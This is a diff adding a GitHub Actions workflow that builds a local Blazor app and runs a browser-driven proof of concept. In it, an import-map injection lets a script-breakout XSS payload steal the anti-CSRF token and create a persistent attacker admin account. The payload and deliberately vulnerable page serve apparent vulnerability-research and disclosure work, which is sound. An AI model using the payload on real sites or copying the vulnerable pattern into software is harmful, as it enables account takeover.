@@ -1,0 +1,485 @@
+name: Import-map durable admin grant validation
+
+on:
+  push:
+    branches:
+      - research/importmap-admin-grant-20261211
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  validate:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: Check out source
+        uses: actions/checkout@v4
+
+      - name: Install .NET 11.0.101
+        uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: 11.0.101
+
+      - name: Create isolated ASP.NET Core Blazor reproducer
+        shell: bash
+        run: |
+          set -euo pipefail
+          ROOT="$RUNNER_TEMP/importmap-admin-grant"
+          rm -rf "$ROOT"
+          mkdir -p "$ROOT/App/Components/Pages" "$ROOT/evidence"
+
+          cat > "$ROOT/global.json" <<'EOF'
+          {
+            "sdk": {
+              "version": "11.0.101",
+              "rollForward": "latestPatch",
+              "allowPrerelease": false
+            }
+          }
+          EOF
+
+          cat > "$ROOT/App/ImportMapAdminGrant.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk.Web">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <RootNamespace>ImportMapAdminGrant</RootNamespace>
+            </PropertyGroup>
+          </Project>
+          EOF
+
+          cat > "$ROOT/App/Program.cs" <<'EOF'
+          using System.Collections.Concurrent;
+          using System.Runtime.InteropServices;
+          using ImportMapAdminGrant.Components;
+          using Microsoft.AspNetCore.Antiforgery;
+          using Microsoft.AspNetCore.Components;
+
+          var builder = WebApplication.CreateBuilder(args);
+          builder.Services.AddRazorComponents();
+          builder.Services.AddHttpContextAccessor();
+          builder.Services.AddAntiforgery(options =>
+          {
+              options.HeaderName = "X-CSRF-TOKEN";
+              options.Cookie.HttpOnly = true;
+              options.Cookie.SameSite = SameSiteMode.Lax;
+              options.Cookie.Path = "/";
+          });
+
+          var app = builder.Build();
+          var users = new ConcurrentDictionary<string, UserRecord>(StringComparer.Ordinal)
+          {
+              ["victim-admin"] = new("victim-password", "admin"),
+          };
+
+          app.Use(async (context, next) =>
+          {
+              if (string.Equals(context.Request.Query["csp"], "true", StringComparison.OrdinalIgnoreCase))
+              {
+                  context.Response.Headers.ContentSecurityPolicy = "script-src 'self'; object-src 'none'; base-uri 'none'";
+              }
+
+              await next();
+          });
+
+          app.MapGet("/runtime", () => Results.Json(new
+          {
+              framework = RuntimeInformation.FrameworkDescription,
+              os = RuntimeInformation.OSDescription,
+              architecture = RuntimeInformation.ProcessArchitecture.ToString(),
+              environmentVersion = Environment.Version.ToString(),
+          }));
+
+          app.MapPost("/login", (LoginRequest request, HttpContext context) =>
+          {
+              if (!users.TryGetValue(request.Username, out var user) || user.Password != request.Password)
+              {
+                  return Results.StatusCode(StatusCodes.Status401Unauthorized);
+              }
+
+              context.Response.Cookies.Append(
+                  "lab_session",
+                  request.Username,
+                  new CookieOptions
+                  {
+                      HttpOnly = true,
+                      SameSite = SameSiteMode.Lax,
+                      Path = "/",
+                  });
+
+              return Results.Json(new { username = request.Username, role = user.Role });
+          });
+
+          app.MapGet("/whoami", (HttpContext context) =>
+          {
+              var username = CurrentUser(context);
+              if (username is null || !users.TryGetValue(username, out var user))
+              {
+                  return Results.StatusCode(StatusCodes.Status401Unauthorized);
+              }
+
+              return Results.Json(new { username, role = user.Role });
+          });
+
+          app.MapGet("/protected", (HttpContext context) =>
+          {
+              var username = CurrentAdmin(context, users);
+              if (username is null)
+              {
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              return Results.Json(new
+              {
+                  username,
+                  role = "admin",
+                  secret = "synthetic-account-recovery-token",
+              });
+          });
+
+          app.MapGet("/admin-users", (HttpContext context) =>
+          {
+              if (CurrentAdmin(context, users) is null)
+              {
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              return Results.Json(users.OrderBy(pair => pair.Key).Select(pair => new
+              {
+                  username = pair.Key,
+                  role = pair.Value.Role,
+              }));
+          });
+
+          app.MapPost("/admin-users", async (CreateUserRequest request, HttpContext context, IAntiforgery antiforgery) =>
+          {
+              if (CurrentAdmin(context, users) is null)
+              {
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              try
+              {
+                  await antiforgery.ValidateRequestAsync(context);
+              }
+              catch (AntiforgeryValidationException)
+              {
+                  return Results.StatusCode(StatusCodes.Status400BadRequest);
+              }
+
+              if (!string.Equals(request.Role, "admin", StringComparison.Ordinal))
+              {
+                  return Results.BadRequest(new { error = "role must be admin in this synthetic validation" });
+              }
+
+              if (!users.TryAdd(request.Username, new UserRecord(request.Password, request.Role)))
+              {
+                  return Results.Conflict(new { error = "user already exists" });
+              }
+
+              return Results.Json(new
+              {
+                  created = true,
+                  username = request.Username,
+                  role = request.Role,
+              });
+          });
+
+          app.MapRazorComponents<App>();
+          app.Run();
+
+          static string? CurrentUser(HttpContext context) =>
+              context.Request.Cookies.TryGetValue("lab_session", out var username) ? username : null;
+
+          static string? CurrentAdmin(HttpContext context, ConcurrentDictionary<string, UserRecord> users)
+          {
+              var username = CurrentUser(context);
+              if (username is null || !users.TryGetValue(username, out var user) || user.Role != "admin")
+              {
+                  return null;
+              }
+
+              return username;
+          }
+
+          public sealed record LoginRequest(string Username, string Password);
+          public sealed record CreateUserRequest(string Username, string Password, string Role);
+          public sealed record UserRecord(string Password, string Role);
+
+          public static class MapFactory
+          {
+              public static ImportMapDefinition Create(string? payload)
+              {
+                  payload = string.IsNullOrEmpty(payload) ? "plugin" : payload;
+                  return new ImportMapDefinition(
+                      new Dictionary<string, string> { [payload] = "./app.js" },
+                      scopes: null,
+                      integrity: null);
+              }
+          }
+
+          public partial class Program;
+          EOF
+
+          cat > "$ROOT/App/Components/App.razor" <<'EOF'
+          <!DOCTYPE html>
+          <html>
+          <head>
+              <meta charset="utf-8" />
+              <HeadOutlet />
+          </head>
+          <body>
+              <Routes />
+          </body>
+          </html>
+          EOF
+
+          cat > "$ROOT/App/Components/Routes.razor" <<'EOF'
+          <Router AppAssembly="typeof(Program).Assembly">
+              <Found Context="routeData">
+                  <RouteView RouteData="routeData" />
+              </Found>
+              <NotFound>
+                  <h1>Not found</h1>
+              </NotFound>
+          </Router>
+          EOF
+
+          cat > "$ROOT/App/Components/_Imports.razor" <<'EOF'
+          @using Microsoft.AspNetCore.Components
+          @using Microsoft.AspNetCore.Components.Routing
+          @using Microsoft.AspNetCore.Components.Web
+          @using Microsoft.AspNetCore.Http
+          @using ImportMapAdminGrant
+          @using ImportMapAdminGrant.Components
+          EOF
+
+          cat > "$ROOT/App/Components/Pages/Home.razor" <<'EOF'
+          @page "/"
+          @inject IHttpContextAccessor HttpContextAccessor
+          @inject Microsoft.AspNetCore.Antiforgery.IAntiforgery Antiforgery
+
+          <PageTitle>Import-map durable admin grant validation</PageTitle>
+          <meta name="csrf-token" content="@RequestToken" />
+          <style>body{font-family:system-ui;margin:2rem;max-width:1100px}pre{white-space:pre-wrap;overflow-wrap:anywhere;border:1px solid #bbb;padding:.75rem}code{overflow-wrap:anywhere}</style>
+          <h1>Administrator account management</h1>
+          <div id="result">not-executed</div>
+          <pre id="grant-result">not-created</pre>
+          <pre id="users-data">not-loaded</pre>
+          <pre id="encoded-control">@Payload</pre>
+          <ImportMap ImportMapDefinition="@Map" />
+
+          @code {
+              private ImportMapDefinition Map { get; set; } = null!;
+              private string Payload { get; set; } = null!;
+              private string RequestToken { get; set; } = null!;
+
+              protected override void OnInitialized()
+              {
+                  var context = HttpContextAccessor.HttpContext ?? throw new InvalidOperationException("No HttpContext");
+                  Payload = context.Request.Query["payload"].ToString();
+                  if (string.IsNullOrEmpty(Payload))
+                  {
+                      Payload = "plugin";
+                  }
+
+                  RequestToken = Antiforgery.GetAndStoreTokens(context).RequestToken ?? string.Empty;
+                  Map = MapFactory.Create(Payload);
+              }
+          }
+          EOF
+
+          cat > "$ROOT/test.js" <<'EOF'
+          const assert = require('node:assert/strict');
+          const fs = require('node:fs');
+          const { chromium } = require('playwright');
+
+          const base = 'http://127.0.0.1:5081';
+          const victimCredentials = { username: 'victim-admin', password: 'victim-password' };
+          const attackerCredentials = { username: 'attacker-admin', password: 'attacker-password' };
+
+          function exploitUrl(payload, csp = false) {
+            const url = new URL(base + '/');
+            url.searchParams.set('payload', payload);
+            if (csp) url.searchParams.set('csp', 'true');
+            return url.toString();
+          }
+
+          async function pageState(page) {
+            return page.evaluate(() => ({
+              result: document.getElementById('result')?.textContent,
+              grantResult: document.getElementById('grant-result')?.textContent,
+              usersData: document.getElementById('users-data')?.textContent,
+              executionMarker: window.__xss ?? null,
+              encodedControlChildElements: document.getElementById('encoded-control')?.childElementCount,
+              cookieVisibleToScript: document.cookie,
+              labSessionVisibleToScript: document.cookie.includes('lab_session='),
+              importMapCount: document.querySelectorAll('script[type="importmap"]').length,
+              scriptCount: document.scripts.length,
+            }));
+          }
+
+          (async () => {
+            const evidence = {
+              timestampUtc: new Date().toISOString(),
+              target: base,
+              controls: {},
+              observations: {},
+            };
+
+            const browser = await chromium.launch({ headless: true });
+            const victimContext = await browser.newContext({ viewport: { width: 1365, height: 900 } });
+            const attackerContext = await browser.newContext({ viewport: { width: 1365, height: 900 } });
+            const victimPage = await victimContext.newPage();
+            const attackerPage = await attackerContext.newPage();
+            const consoleMessages = [];
+            victimPage.on('console', message => consoleMessages.push(`${message.type()}: ${message.text()}`));
+
+            evidence.runtime = await victimContext.request.get(`${base}/runtime`).then(response => response.json());
+
+            evidence.controls.anonymousUsersStatus = (await fetch(`${base}/admin-users`)).status;
+            evidence.controls.anonymousCreateStatus = (await fetch(`${base}/admin-users`, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ username: 'anonymous-admin', password: 'x', role: 'admin' }),
+            })).status;
+            assert.equal(evidence.controls.anonymousUsersStatus, 403);
+            assert.equal(evidence.controls.anonymousCreateStatus, 403);
+
+            const attackerLoginBefore = await attackerContext.request.post(`${base}/login`, { data: attackerCredentials });
+            evidence.controls.attackerLoginBeforeStatus = attackerLoginBefore.status();
+            assert.equal(attackerLoginBefore.status(), 401);
+
+            const victimLogin = await victimContext.request.post(`${base}/login`, { data: victimCredentials });
+            evidence.controls.victimLoginStatus = victimLogin.status();
+            assert.equal(victimLogin.status(), 200);
+
+            const usersBefore = await victimContext.request.get(`${base}/admin-users`).then(response => response.json());
+            evidence.controls.usersBefore = usersBefore;
+            assert.deepEqual(usersBefore, [{ username: 'victim-admin', role: 'admin' }]);
+
+            const createWithoutToken = await victimContext.request.post(`${base}/admin-users`, {
+              data: { username: 'no-token-admin', password: 'x', role: 'admin' },
+            });
+            evidence.controls.createWithoutAntiforgeryStatus = createWithoutToken.status();
+            assert.equal(createWithoutToken.status(), 400);
+
+            await victimPage.goto(exploitUrl('plugin'), { waitUntil: 'networkidle' });
+            evidence.observations.start = await pageState(victimPage);
+            assert.equal(evidence.observations.start.result, 'not-executed');
+            assert.equal(evidence.observations.start.grantResult, 'not-created');
+            assert.equal(evidence.observations.start.executionMarker, null);
+            assert.equal(evidence.observations.start.encodedControlChildElements, 0);
+            await victimPage.screenshot({ path: 'evidence/04-admin-grant-start.png', fullPage: true });
+
+            const payload = "</script><script>document.getElementById('result').textContent='xss-executed';window.__xss=1;setTimeout(async()=>{const token=document.querySelector('meta[name=csrf-token]').content;const response=await fetch('/admin-users',{method:'POST',headers:{'Content-Type':'application/json','X-CSRF-TOKEN':token},body:JSON.stringify({username:'attacker-admin',password:'attacker-password',role:'admin'})});const body=await response.text();document.getElementById('grant-result').textContent=body;const users=await fetch('/admin-users').then(r=>r.text());document.getElementById('users-data').textContent=users;},3000)</script>";
+
+            await victimPage.goto(exploitUrl(payload, true), { waitUntil: 'networkidle' });
+            await victimPage.waitForTimeout(4000);
+            evidence.controls.cspControl = await pageState(victimPage);
+            assert.equal(evidence.controls.cspControl.result, 'not-executed');
+            assert.equal(evidence.controls.cspControl.executionMarker, null);
+            const usersAfterCsp = await victimContext.request.get(`${base}/admin-users`).then(response => response.json());
+            evidence.controls.usersAfterCsp = usersAfterCsp;
+            assert.deepEqual(usersAfterCsp, [{ username: 'victim-admin', role: 'admin' }]);
+            const attackerLoginAfterCsp = await attackerContext.request.post(`${base}/login`, { data: attackerCredentials });
+            evidence.controls.attackerLoginAfterCspStatus = attackerLoginAfterCsp.status();
+            assert.equal(attackerLoginAfterCsp.status(), 401);
+
+            const maliciousUrl = exploitUrl(payload);
+            const rawResponse = await victimContext.request.get(maliciousUrl);
+            const rawHtml = await rawResponse.text();
+            evidence.observations.rawBreakoutPresent = rawHtml.includes('</script><script>');
+            assert.equal(evidence.observations.rawBreakoutPresent, true);
+            fs.writeFileSync('evidence/raw-malicious-response.html', rawHtml);
+
+            await victimPage.goto(maliciousUrl, { waitUntil: 'domcontentloaded' });
+            await victimPage.waitForFunction(() => window.__xss === 1);
+            evidence.observations.exploit = await pageState(victimPage);
+            assert.equal(evidence.observations.exploit.grantResult, 'not-created');
+            assert.equal(evidence.observations.exploit.labSessionVisibleToScript, false);
+            await victimPage.screenshot({ path: 'evidence/05-admin-grant-exploit.png', fullPage: true });
+
+            await victimPage.waitForFunction(() => document.getElementById('grant-result').textContent.includes('"created":true'), null, { timeout: 15000 });
+            evidence.observations.impact = await pageState(victimPage);
+            assert.match(evidence.observations.impact.grantResult, /"created":true/);
+            assert.match(evidence.observations.impact.usersData, /attacker-admin/);
+            assert.equal(evidence.observations.impact.labSessionVisibleToScript, false);
+            await victimPage.screenshot({ path: 'evidence/06-admin-grant-impact.png', fullPage: true });
+
+            const usersAfter = await victimContext.request.get(`${base}/admin-users`).then(response => response.json());
+            evidence.observations.usersAfter = usersAfter;
+            assert.deepEqual(usersAfter, [
+              { username: 'attacker-admin', role: 'admin' },
+              { username: 'victim-admin', role: 'admin' },
+            ]);
+
+            const attackerLoginAfter = await attackerContext.request.post(`${base}/login`, { data: attackerCredentials });
+            evidence.observations.attackerLoginAfterStatus = attackerLoginAfter.status();
+            assert.equal(attackerLoginAfter.status(), 200);
+
+            const attackerWhoami = await attackerContext.request.get(`${base}/whoami`);
+            evidence.observations.attackerWhoami = await attackerWhoami.json();
+            assert.deepEqual(evidence.observations.attackerWhoami, { username: 'attacker-admin', role: 'admin' });
+
+            const attackerProtected = await attackerContext.request.get(`${base}/protected`);
+            evidence.observations.attackerProtectedStatus = attackerProtected.status();
+            evidence.observations.attackerProtectedBody = await attackerProtected.json();
+            assert.equal(attackerProtected.status(), 200);
+            assert.equal(evidence.observations.attackerProtectedBody.username, 'attacker-admin');
+            assert.match(evidence.observations.attackerProtectedBody.secret, /synthetic-account-recovery-token/);
+
+            await attackerPage.goto(`${base}/protected`, { waitUntil: 'networkidle' });
+            await attackerPage.screenshot({ path: 'evidence/07-attacker-independent-session.png', fullPage: true });
+
+            evidence.consoleMessages = consoleMessages;
+            fs.writeFileSync('evidence/runtime-admin-grant.json', JSON.stringify(evidence, null, 2));
+            await browser.close();
+          })().catch(error => {
+            console.error(error);
+            process.exitCode = 1;
+          });
+          EOF
+
+      - name: Build and run durable admin grant validation
+        shell: bash
+        run: |
+          set -euo pipefail
+          ROOT="$RUNNER_TEMP/importmap-admin-grant"
+          cd "$ROOT"
+          dotnet --info > evidence/dotnet-info.txt
+          dotnet --list-runtimes > evidence/dotnet-runtimes.txt
+          dotnet restore App/ImportMapAdminGrant.csproj
+          dotnet run --project App/ImportMapAdminGrant.csproj --configuration Release --urls http://127.0.0.1:5081 > evidence/app.log 2>&1 &
+          APP_PID=$!
+          trap 'kill "$APP_PID" 2>/dev/null || true' EXIT
+          for i in $(seq 1 90); do
+            if curl -fsS 'http://127.0.0.1:5081/?payload=plugin' >/dev/null; then
+              break
+            fi
+            if ! kill -0 "$APP_PID" 2>/dev/null; then
+              cat evidence/app.log
+              exit 1
+            fi
+            sleep 1
+          done
+          npm init -y >/dev/null
+          npm install playwright >/dev/null
+          npx playwright install --with-deps chromium >/dev/null
+          node test.js
+          cp App/Program.cs evidence/Program.cs
+          cp App/Components/Pages/Home.razor evidence/Home.razor
+          cp test.js evidence/browser-admin-grant-test.js
+          cat evidence/runtime-admin-grant.json
+
+      - name: Upload raw durable admin grant evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: importmap-admin-grant
+          path: ${{ runner.temp }}/importmap-admin-grant/evidence
+          if-no-files-found: error
+          retention-days: 7
